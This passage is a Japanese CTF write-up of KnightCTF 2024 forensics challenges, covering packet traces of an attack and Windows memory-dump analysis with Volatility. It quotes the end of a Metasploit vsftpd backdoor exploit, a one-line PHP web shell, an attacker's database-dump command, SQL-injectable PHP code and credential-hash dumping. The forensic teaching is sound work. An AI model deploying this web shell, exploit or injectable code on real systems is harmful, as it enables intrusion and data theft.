+		<span style="color:var(--astro-code-token-keyword)">if</span> r <span style="color:var(--astro-code-token-keyword)">!~</span> <span style="color:var(--astro-code-token-keyword)">/</span>uid<span style="color:var(--astro-code-token-keyword)">=/</span>
+			<span style="color:var(--astro-code-token-function)">print_error</span>(<span style="color:var(--astro-code-token-string-expression)">"The service on port 6200 does not appear to be a shell"</span>)
+			<span style="color:var(--astro-code-token-function)">disconnect</span>(s)
+			<span style="color:var(--astro-code-token-keyword)">return</span>
+		end
+
+		<span style="color:var(--astro-code-token-function)">print_good</span>(<span style="color:var(--astro-code-token-string-expression)">"UID: #{r.strip}"</span>)
+
+		s.<span style="color:var(--astro-code-token-function)">put</span>(<span style="color:var(--astro-code-token-string-expression)">"nohup "</span> <span style="color:var(--astro-code-token-keyword)">+</span> payload.encoded <span style="color:var(--astro-code-token-keyword)">+</span> <span style="color:var(--astro-code-token-string-expression)">" &gt;/dev/null 2&gt;&amp;1"</span>)
+		<span style="color:var(--astro-code-token-function)">handler</span>(s)
+	end
+
+end
+</code></pre>
+<p>参考：<a href="https://www.exploit-db.com/exploits/17491">vsftpd 2.3.4 - Backdoor Command Execution (Metasploit) - Unix remote Exploit</a></p>
+<p>コードを見てみると、FTP サービスに送り込んでいる攻撃クエリの作り方や、シェル確保後の実行コマンドが Metasploit のスクリプトと一致していることがわかります。</p>
+<h3 id="hidden-fileforensic">Hidden File(Forensic)</h3>
+<blockquote>
+<p>What's the flag of the hidden file?</p>
+<p>Please use the attachment of the first challenge.</p>
+</blockquote>
+<p>リバースシェルの一連のパケットをトレースすると、以下のように <code>Fl4g.tXT</code> というファイルのデータを取得していることがわかります。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash"><span style="color:var(--astro-code-token-function)">.</span><span style="color:var(--astro-code-token-string)">]0</span>;<span style="color:var(--astro-code-token-function)">root@kctf:</span> <span style="color:var(--astro-code-token-string)">/root..[</span><span style="color:var(--astro-code-token-constant)">01</span>;<span style="color:var(--astro-code-token-function)">32mroot@kctf.[00m:.[01</span>;<span style="color:var(--astro-code-token-function)">34m/root.[00m#</span> <span style="color:var(--astro-code-token-string)">cat</span> <span style="color:var(--astro-code-token-string)">.Fl4g.tXT</span>
+<span style="color:var(--astro-code-token-function)">cat</span> <span style="color:var(--astro-code-token-string)">.Fl4g.tXT</span>
+<span style="color:var(--astro-code-token-function)">Hi!</span> 
+<span style="color:var(--astro-code-token-function)">You</span><span style="color:var(--astro-code-token-function)">'ve come this far analyzing the file. Good Job. :D </span>
+<span style="color:var(--astro-code-token-function)">Here'</span><span style="color:var(--astro-code-token-function)">s</span> <span style="color:var(--astro-code-token-string)">something</span> <span style="color:var(--astro-code-token-string)">for</span> <span style="color:var(--astro-code-token-string)">you.</span> <span style="color:var(--astro-code-token-string)">Hope</span> <span style="color:var(--astro-code-token-string)">you</span> <span style="color:var(--astro-code-token-string)">get</span> <span style="color:var(--astro-code-token-string)">it..</span> ;<span style="color:var(--astro-code-token-function)">P</span>
+
+<span style="color:var(--astro-code-token-function)">37n3vq6rp6k05ov33o5fy5b33sj3rq2sy4p56735853h9</span>
+</code></pre>
+<p>この <code>37n3vq6rp6k05ov33o5fy5b33sj3rq2sy4p56735853h9</code> という文字列が怪しそうですが、このままでは何のデータなのかわかりません。</p>
+<p>他の方の Writeup を読む限り、どうやら Guess で暗号化方法を特定するのが想定解っぽいです。</p>
+<p>Twin-Hex Cipher について知識があれば、確かに出力結果がよく似ていることを予想できそうです。(知らなかった)</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122141724219.png" alt="image-20240122141724219"></p>
+<p>以下のサイトで Flag を復号すると正しい Flag が <code>KCTF{ExPloItiNg_S3RvEr_Is_fUN}</code> であることを特定できます。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122141845248.png" alt="image-20240122141845248"></p>
+<p>参考：<a href="https://www.calcresult.com/misc/cyphers/twin-hex.html">Twin-Hex Cypher encoder and decoder from CalcResult Universal Calculators</a></p>
+<h3 id="confidentialforensic">Confidential(Forensic)</h3>
+<blockquote>
+<p>There's something confidential. Can you find it?</p>
+</blockquote>
+<p>HTTP オブジェクトを列挙すると、maybeconfidential.zip というファイルが盗まれていることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122142146880.png" alt="image-20240122142146880"></p>
+<p>このファイルを解凍すると、以下のような画像が埋め込まれた Doc ファイルが見つかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122142402072.png" alt="image-20240122142402072"></p>
+<p>画像ファイルを取り出しても何も見つからなかったので Doc ファイルを unzip してみたところ、Flag を含むファイルを見つけることができました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122142752179.png" alt="image-20240122142752179"></p>
+<h3 id="backdoorforensic">BackDoor(Forensic)</h3>
+<blockquote>
+<p>What is the backdoor file name?</p>
+</blockquote>
+<p>リバースシェルの一連のパケットをトレースしていくと、<code>&lt;?php echo system("$_GET['cmd']");?&gt;</code> を埋め込んだ PHP ファイルが <code>.621b4CkD0oR.php5</code> として作成されていることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122143741729.png" alt="image-20240122143741729"></p>
+<p>そこで、正しい Flag が <code>KCTF{.621b4CkD0oR.php5}</code> であることを特定できます。</p>
+<h3 id="backdoor-pathforensic">BackDoor Path(Forensic)</h3>
+<blockquote>
+<p>What is the full path of the backdoor in the server?</p>
+</blockquote>
+<p>これは先ほど確認したバックドアファイルのパスがそのまま Flag になります。</p>
+<p><code>KCTF{/var/www/html/app/assets/.621b4CkD0oR.php5}</code> が正しい Flag です。</p>
+<h3 id="super-adminforensic">Super Admin(Forensic)</h3>
+<blockquote>
+<p>What is the super admin password in the web application?</p>
+</blockquote>
+<p>リバースシェルの通信トレースを読むと <code>mysqldump -u db_user -p kctf2021 &gt; backup.sql</code>  コマンドでデータベースをダンプしたファイルを盗み出されていることがわかります。</p>
+<p>どうやらこのファイルが Attachment で提供されたダンプファイルに一致していそうです。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122151507889.png" alt="image-20240122151507889"></p>
+<p>適当なオンラインツールで <code>5f27f7648285dec7954f5ee1ad696841</code> のハッシュを解析するとパスワードが <code>letmeinroot</code> であることを特定できます。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122151613025.png" alt="image-20240122151613025"></p>
+<p>正しい Flag は <code>KCTF{letmeinroot}</code> でした。</p>
+<h3 id="admin-flagforensic">Admin Flag(Forensic)</h3>
+<blockquote>
+<p>Can you find the Admin Flag of the web server.?</p>
+</blockquote>
+<p>HTTP オブジェクトを見ると、app_bak.zip というファイルが盗まれていることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122151816621.png" alt="image-20240122151816621"></p>
+<p>これを展開していくと、root ロールかどうかを検証しているコードが見つかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122152026973.png" alt="image-20240122152026973"></p>
+<p>このままでは Flag にならなかったので CyberChef で Magic にかけたところ、Base85 でエンコードされた Flag であることを特定できました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240122152127751.png" alt="image-20240122152127751"></p>
+<p>正しい Flag は <code>KCTF{y0U_G0t_tHe_AdMin_Fl4g}</code> でした。</p>
+<h3 id="vulnforensic">Vuln(Forensic)</h3>
+<blockquote>
+<p>What was the vulnerability on the edit task page &amp; what parameter was vulnerable?</p>
+</blockquote>
+<p>パケットを見ると、process_edit_task.php に対して SQLi と思われる攻撃が繰り返し行われていることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123213707514.png" alt="image-20240123213707514"></p>
+<p>先ほどダウンロードしたアプリケーションのソースコードを見ると、以下のようなコードが埋め込まれており、GET リクエストに taskId が存在する場合には、その値をそのまま SQL クエリとして実行できる実装になっていることがわかります。</p>
+<pre class="astro-code" data-language="php" tabindex="0"><code class="language-php"><span style="color:var(--astro-code-token-keyword)">&lt;?</span>php 
+<span style="color:var(--astro-code-token-function)">session_start</span><span style="color:var(--astro-code-token-punctuation)">()</span>;
+
+<span style="color:var(--astro-code-token-keyword)">include</span>(<span style="color:var(--astro-code-token-string-expression)">"../models/db.php"</span>);
+
+<span style="color:var(--astro-code-token-keyword)">if</span>(<span style="color:var(--astro-code-token-function)">isset</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$_GET[</span><span style="color:var(--astro-code-token-string-expression)">'taskId'</span><span style="color:var(--astro-code-token-function)">]</span><span style="color:var(--astro-code-token-punctuation)">)</span>){
+    $uuid <span style="color:var(--astro-code-token-keyword)">=</span> $_GET[<span style="color:var(--astro-code-token-string-expression)">'taskId'</span>];
+
+    $sql <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-keyword)">SELECT</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-keyword)">*</span><span style="color:var(--astro-code-token-string-expression)"> </span><span style="color:var(--astro-code-token-keyword)">FROM</span><span style="color:var(--astro-code-token-string-expression)"> `tasks` </span><span style="color:var(--astro-code-token-keyword)">WHERE</span><span style="color:var(--astro-code-token-string-expression)"> `uuid` </span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)"> $uuid"</span>;
+    $result <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">mysqli_query</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$conn</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> $sql</span><span style="color:var(--astro-code-token-punctuation)">)</span>;
+}
+
+<span style="color:var(--astro-code-token-keyword)">if</span>(<span style="color:var(--astro-code-token-function)">isset</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$_POST[</span><span style="color:var(--astro-code-token-string-expression)">'update_task_btn'</span><span style="color:var(--astro-code-token-function)">]</span><span style="color:var(--astro-code-token-punctuation)">)</span>){
+    <span style="color:var(--astro-code-token-keyword)">if</span>(<span style="color:var(--astro-code-token-function)">isset</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$_POST[</span><span style="color:var(--astro-code-token-string-expression)">'taskDescription'</span><span style="color:var(--astro-code-token-function)">]</span><span style="color:var(--astro-code-token-punctuation)">)</span> <span style="color:var(--astro-code-token-keyword)">&amp;&amp;</span> <span style="color:var(--astro-code-token-function)">isset</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$_POST[</span><span style="color:var(--astro-code-token-string-expression)">'taskStatus'</span><span style="color:var(--astro-code-token-function)">]</span><span style="color:var(--astro-code-token-punctuation)">)</span>) {
+        $taskDescription <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">mysqli_real_escape_string</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$conn</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> $_POST[</span><span style="color:var(--astro-code-token-string-expression)">'taskDescription'</span><span style="color:var(--astro-code-token-function)">]</span><span style="color:var(--astro-code-token-punctuation)">)</span>;
+        $taskStatus <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">mysqli_real_escape_string</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$conn</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> $_POST[</span><span style="color:var(--astro-code-token-string-expression)">'taskStatus'</span><span style="color:var(--astro-code-token-function)">]</span><span style="color:var(--astro-code-token-punctuation)">)</span>;
+
+        $sql <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-string-expression)">"</span><span style="color:var(--astro-code-token-keyword)">UPDATE</span><span style="color:var(--astro-code-token-string-expression)"> `tasks` </span><span style="color:var(--astro-code-token-keyword)">SET</span><span style="color:var(--astro-code-token-string-expression)"> `task_desc` </span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)"> '$taskDescription', `task_status` </span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)"> '$taskStatus' </span><span style="color:var(--astro-code-token-keyword)">WHERE</span><span style="color:var(--astro-code-token-string-expression)"> `uuid` </span><span style="color:var(--astro-code-token-keyword)">=</span><span style="color:var(--astro-code-token-string-expression)"> $uuid"</span>;
+        $result <span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">mysqli_query</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-function)">$conn</span><span style="color:var(--astro-code-token-punctuation)">,</span><span style="color:var(--astro-code-token-function)"> $sql</span><span style="color:var(--astro-code-token-punctuation)">)</span>;
+        <span style="color:var(--astro-code-token-keyword)">if</span>($result){
+            <span style="color:var(--astro-code-token-function)">echo</span> <span style="color:var(--astro-code-token-string-expression)">"Task Updated Successfully. Redirecting..."</span>;
+            <span style="color:var(--astro-code-token-function)">header</span><span style="color:var(--astro-code-token-punctuation)">(</span><span style="color:var(--astro-code-token-string-expression)">"refresh:2; url=../views/tasks.php"</span><span style="color:var(--astro-code-token-punctuation)">)</span>;
+        }<span style="color:var(--astro-code-token-keyword)">else</span>{
+            <span style="color:var(--astro-code-token-function)">echo</span> <span style="color:var(--astro-code-token-string-expression)">"Unknown Error. Please contact admin."</span>;
+            <span style="color:var(--astro-code-token-keyword)">die</span>();
+        }
+    }
+}
+<span style="color:var(--astro-code-token-keyword)">?&gt;</span>
+</code></pre>
+<p>そのため、正しい Flag は <code>KCTF{sqli_taskId}</code> になります。</p>
+<h3 id="famous-tool-2forensic">Famous Tool 2(Forensic)</h3>
+<blockquote>
+<p>What tool did the attacker use to identify the vulnerability of edit task page?
+Flag Format: KCTF{toolname/version}</p>
+</blockquote>
+<p>SQLi のリクエストを発行しているパケットを見ればすぐにわかる通り、<code>KCTF{sqlmap/1.7.10#stable}</code> が正しい Flag になります。</p>
+<h3 id="something-interestingforensic">Something Interesting(Forensic)</h3>
+<blockquote>
+<p>There’s something interesting. Can you find it?
+Flag Format: KCTF{fl4G}</p>
+</blockquote>
+<p>問題文のヒントが少なすぎてわかりませんでしたが、どうやら取得した backup.sql の中の暗号化文字列を ROT47 で復号したものが正しい Flag となったようです。</p>
+<h3 id="hidden-pageforensic">Hidden Page(Forensic)</h3>
+<blockquote>
+<p>There was a hidden page which was only accessible to root &amp; was removed from the web app for security purpose. Can you find it?</p>
+</blockquote>
+<p>アプリケーションのコードを読むと、root ユーザのときだけアクセスできる terminal-13337.php というページがあることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123214423979.png" alt="image-20240123214423979"></p>
+<p>そのため、<code>KCTF{terminal-13337.php}</code> が正しい Flag になります。</p>
+<h3 id="db-detailsforensic">DB Details(Forensic)</h3>
+<blockquote>
+<p>What is the database username &amp; databasename?</p>
+</blockquote>
+<p>これもコード見ればわかります。</p>
+<p>後半の問題なのでサービス問題なのかも。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123214615234.png" alt="image-20240123214615234"></p>
+<h3 id="api-keyforensic">API Key(Forensic)</h3>
+<blockquote>
+<p>What’s the API Key?
+Flag Format: KCTF{API-KEY}</p>
+</blockquote>
+<p>上に同じく。</p>
+<p>最後の問題にして一番簡単かもしれないですね。</p>
+<h2 id="digital-forensics">Digital Forensics</h2>
+<h3 id="osforensic">OS(Forensic)</h3>
+<blockquote>
+<p>My boss, Muhammad, sent me this dump file of a memory. He told me that this OS has a malware virus that runs automatically. I need to find some more information about this OS, and the hacker also created some files in this OS. He gave me a task to solve this within 24 hours. I am afraid. Will you please help me? My boss sent some questions; please solve them on my behalf. There are total 7 challenges in this series. Best of luck.</p>
+<p>What is the OS version?</p>
+<p>Flag Format: KCTF{1.1.1111.11111}</p>
+</blockquote>
+<p>Windows のダンプファイルが与えられるので OS のバージョン情報を特定せよとの問題でした。</p>
+<p><code>!analyze -v</code> をかけて表示されたバージョン情報を含む <code>KCTF{7.1.7601.24214}</code> が Flag になりました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240121185136134.png" alt="image-20240121185136134"></p>
+<h3 id="passwordforensic">Password(Forensic)</h3>
+<blockquote>
+<p>What is the login password of the OS?</p>
+</blockquote>
+<p>解析中のダンプファイルから OS のログインパスワードを取得すればよさそうです。</p>
+<p>WinDbg コマンドを組み合わせてレジストリ情報から抜き出してもいいですが、面倒なので Volatility を使うことにします。</p>
+<p>REMNux 環境で <code>vol3 -f KnightSquad.DMP windows.hashdump</code> コマンドを使用しました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123215721932.png" alt="image-20240123215721932"></p>
+<p>ここから、siam というユーザのパスワードが <code>squad</code> であることを特定できました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123215846068.png" alt="image-20240123215846068"></p>
+<p>正しい Flag は <code>KCTF{squad}</code> になります。</p>
+<h3 id="ip-addrforensic">IP Addr(Forensic)</h3>
+<blockquote>
+<p>What is the IP address of this system?</p>
+</blockquote>
+<p>システムの IP アドレスを求める問題です。</p>
+<p>こちらも面倒なので Vollatility で解きます。</p>
+<p>適当に <code>vol3 -f KnightSquad.DMP windows.netscan</code> でローカルアドレスを調べました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123220410862.png" alt="image-20240123220410862"></p>
+<p>正しい Flag は <code>KCTF{10.0.2.15}</code> になることを特定できました。</p>
+<h3 id="noteforensic">Note(Forensic)</h3>
+<blockquote>
+<p>My boss has written something in the text file. Could you please help me find it?</p>
+</blockquote>
+<p>次は何らかのテキストファイルに書き込まれた情報を抽出せよとの問題のようです。</p>
+<p>こちらも Vollatility で解く方が簡単そうです。</p>
+<p>とりあえず <code>vol3 -f KnightSquad.DMP windows.filescan.FileScan</code> コマンドでファイルオブジェクトを収集します。</p>
+<p>結果を grep すると、ユーザプロファイル配下に以下の 3 つのテキストファイルが存在していそうなことがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123221213052.png" alt="image-20240123221213052"></p>
+<p>だめもとでこれらのファイルに対して <code>windows.dumpfiles.DumpFiles</code> をかけてみましたが残念ながらファイルは取得できませんでした。</p>
+<p>テキストファイルなどはキャッシュされていない場合が多いので仕方ないですね。</p>
+<p>次は <code>windows.cmdline.CmdLine</code> を試します。</p>
+<p>これを見ると、Notepad のプロセスが 1 つ存在していることがわかります。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123221709967.png" alt="image-20240123221709967"></p>
+<p>プロセスメモリの中身を読むため、WinDbg を使用します。</p>
+<p>まずは notepad.exe のプロセスオブジェクトのアドレスを特定します。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123221839130.png" alt="image-20240123221839130"></p>
+<p>このプロセスにコンテキストを変更して調べようと思ったものの、ページアウトしてしまっているようで調査できませんでした。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123222037307.png" alt="image-20240123222037307"></p>
+<p>やけくそで strings をかけてみたところ、次の Execution の Flag を取得することができましたが、この問題の Flag は取得できませんでした。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123223020408.png" alt="image-20240123223020408"></p>
+<p>色々調べた結果、 <code>windows.dumpfiles.DumpFiles</code> では取得できなかったファイルが、Volatility 2 の dumpfiles を使うと取得できる場合あることがわかりました。(違いがいまいちよくわかってないです。キャッシュマネージャから取ってくるわけではないのかも？)</p>
+<p>そこで、<code>volatility_2.6_win64_standalone.exe -f KnightSquad.DMP --profile=Win7SP1x64_23418 dumpfiles -Q 0xb9ba7bb0 --name file -D outdir</code> でテキストファイルを出力しました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123224319656.png" alt="image-20240123224319656"></p>
+<p>テキストファイルの中には、Base64 エンコードされた Flag が埋め込まれていたため、正しい Flag が <code>KCTF{Respect_Y0ur_Her4nki}</code> であることを特定できました。</p>
+<pre class="astro-code" data-language="bash" tabindex="0"><code class="language-bash">S0NURntSZXNwZWN0X1kwdXJfSGVyNG5raX0<span style="color:var(--astro-code-token-keyword)">=</span> <span style="color:var(--astro-code-token-function)">RISC</span> <span style="color:var(--astro-code-token-string)">OS</span>
+<span style="color:var(--astro-code-token-function)">RISCOS</span>
+<span style="color:var(--astro-code-token-function)">Fire</span> <span style="color:var(--astro-code-token-string)">OS</span>
+<span style="color:var(--astro-code-token-function)">FireOS</span>
+<span style="color:var(--astro-code-token-function)">macOS</span>
+<span style="color:var(--astro-code-token-function)">mac</span> <span style="color:var(--astro-code-token-string)">OS</span>
+<span style="color:var(--astro-code-token-function)">Mac</span> <span style="color:var(--astro-code-token-string)">OS</span> <span style="color:var(--astro-code-token-string)">X</span>
+</code></pre>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123224540625.png" alt="image-20240123224540625"></p>
+<h3 id="executionforensic">Execution(Forensic)</h3>
+<blockquote>
+<p>My leader, Noman Prodhan, executed something in the cmd of this infected machine. Could you please figure out what he actually executed?</p>
+</blockquote>
+<p>ダンプファイルを strings した結果から、<code>KCTF{W3_AR3_tH3_Kn1GHt}</code>  が Flag になることがわかりました。</p>
+<h3 id="path-of-the-executableforensic">Path of the Executable(Forensic)</h3>
+<blockquote>
+<p>What is the path folder of the executable file which execute privious flag?</p>
+</blockquote>
+<p><code>strings -a -t d -el KnightSquad.DMP | grep KCTF{</code> で grep した結果を見ると、<code>C:\Users\siam&gt;C:\Users\siam\Documents\windows.bat</code> が前回の Flag を出力していることがわかります。</p>
+<p>そのため、<code>KCTF{C:\Users\siam\Documents}</code> が正解の Flag であることがわかりました。</p>
+<h3 id="maliciousforensic">Malicious(Forensic)</h3>
+<blockquote>
+<p>What is the malicious software name?</p>
+</blockquote>
+<p><code>windows.filescan.FileScan</code> を実行した際の出力の中に怪しげなファイルがあることをすでに特定済みでしたので、<code>KCTF{MadMan.exe}</code> が正しい Flag になることがわかりました。</p>
+<p><img src="/media/2024-01-21-ctf-kight-ctf-2024/image-20240123225135938.png" alt="image-20240123225135938"></p>
+<h2 id="まとめ">まとめ</h2>
+<p>問題数多くて Writeup 書くの疲れました。</p>
+<p>やっぱフォレンジックは楽しいですね。</p>
+</div><section class="comments" aria-labelledby="comments-title" data-astro-cid-nuen6n26><div class="comments-heading" data-astro-cid-nuen6n26><h2 id="comments-title" data-astro-cid-nuen6n26><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-message-square" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M22 17a2 2 0 0 1-2 2H6.828a2 2 0 0 0-1.414.586l-2.202 2.202A.71.71 0 0 1 2 21.286V5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2z"></path></svg>コメント</h2><a href="https://github.com/kash1064/Kaeru-no-Himitsukichi-Public/discussions" lang="en" data-astro-cid-nuen6n26>GitHub Discussions <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a></div><p data-astro-cid-nuen6n26>コメントの投稿には GitHub へのログインが必要です。</p><div id="comments" class="giscus" data-repo="kash1064/Kaeru-no-Himitsukichi-Public" data-repo-id="R_kgDOIVBBDA" data-category="Announcements" data-category-id="DIC_kwDOIVBBDM4C7HMf" data-mapping="specific" data-term="ctf-knight-ctf-2024" data-strict="1" data-lang="ja" data-reactions-enabled="1" data-emit-metadata="0" data-input-position="top" data-loading="lazy" data-astro-cid-nuen6n26></div></section><script type="module">var e=document.documentElement,t=`https://giscus.app`,n=()=>e.dataset.theme===`dark`?`dark_dimmed`:`light`;document.querySelectorAll(`.comments .giscus`).forEach(r=>{function i(){r.querySelector(`iframe`)?.contentWindow?.postMessage({giscus:{setConfig:{theme:n()}}},t)}function a(n){n.origin===t&&n.data?.giscus?.resizeHeight&&n.source===r.querySelector(`iframe`)?.contentWindow&&(window.removeEventListener(`message`,a),i(),new MutationObserver(i).observe(e,{attributeFilter:[`data-theme`]}))}window.addEventListener(`message`,a);let o=document.createElement(`script`);o.src=t+`/client.js`,o.async=!0,o.crossOrigin=`anonymous`,Object.assign(o.dataset,r.dataset,{theme:n()}),o.onerror=()=>{window.removeEventListener(`message`,a),r.textContent=e.lang===`en`?`Could not load comments.`:`コメントを読み込めませんでした。`},r.after(o)});</script></article></main><footer class="site-footer" data-astro-cid-nns7i3if><div class="wrap" data-astro-cid-nns7i3if><section class="footer-profile" aria-label="著者プロフィール" data-astro-cid-nns7i3if><img class="site-icon" src="/icon.png" width="88" height="88" alt="" loading="lazy" data-astro-cid-nns7i3if><div class="identity" data-astro-cid-nns7i3if><h2 lang="ja" data-astro-cid-nns7i3if>かしわば</h2><span data-astro-cid-nns7i3if>@kash1064</span></div><p data-astro-cid-nns7i3if>リバースエンジニアは廃業しローカル LLM 屋を目指しています。WinDbg と AntiVirus が好き。</p><a class="more" href="/about/" lang="en" data-astro-cid-nns7i3if>Profile <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M5 12h14"></path><path d="m12 5 7 7-7 7"></path></svg></a></section><nav class="footer-links" aria-label="Links" lang="en" data-astro-cid-nns7i3if><h2 data-astro-cid-nns7i3if>Links</h2><a href="https://github.com/kash1064" rel="me" data-astro-cid-nns7i3if>GitHub <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="https://x.com/kash1064" rel="me" data-astro-cid-nns7i3if>X <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="/rss.xml" data-astro-cid-nns7i3if>RSS <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-rss" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M4 11a9 9 0 0 1 9 9"></path><path d="M4 4a16 16 0 0 1 16 16"></path><circle cx="5" cy="19" r="1"></circle></svg></a></nav><div class="footer-base" data-astro-cid-nns7i3if><a href="/" class="copyright" lang="ja" data-astro-cid-nns7i3if>© 2026 かえるのひみつきち</a><a href="#top" lang="en" data-astro-cid-nns7i3if>Back to top <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="m5 12 7-7 7 7"></path><path d="M12 19V5"></path></svg></a></div></div></footer><dialog id="search" aria-label="記事を検索" data-index="/search.json"><div class="search-box"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><input autofocus type="search" aria-label="キーワード" placeholder="記事タイトル・概要・タグを検索"><form method="dialog"><button class="icon-button" aria-label="閉じる"><svg xmlns="http://www.w3.org/2000/svg" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-x" aria-hidden="true"><path d="M18 6 6 18"></path><path d="m6 6 12 12"></path></svg></button></form></div><p class="search-status" role="status"></p><div class="results"></div></dialog><script type="module">var e=document.documentElement,t=document.querySelector(`.theme`);t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`)),t.onclick=()=>{e.dataset.theme=e.dataset.theme===`dark`?`light`:`dark`,t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`));try{localStorage.setItem(`theme`,e.dataset.theme)}catch{}};var n=document.querySelector(`.nav-toggle`),r=document.querySelector(`nav`);function i(e){r.classList.toggle(`open`,e),n.setAttribute(`aria-expanded`,String(e))}n.onclick=()=>i(!r.classList.contains(`open`)),document.addEventListener(`click`,e=>{e.target instanceof Node&&!n.contains(e.target)&&i(!1)});var a=document.querySelector(`#search`),o=a.querySelector(`input`),s=a.querySelector(`.results`),c=a.querySelector(`.search-status`),l=e.lang===`en`,u,d=e=>e.normalize(`NFKC`).toLowerCase();function f(){if(!u)return;let 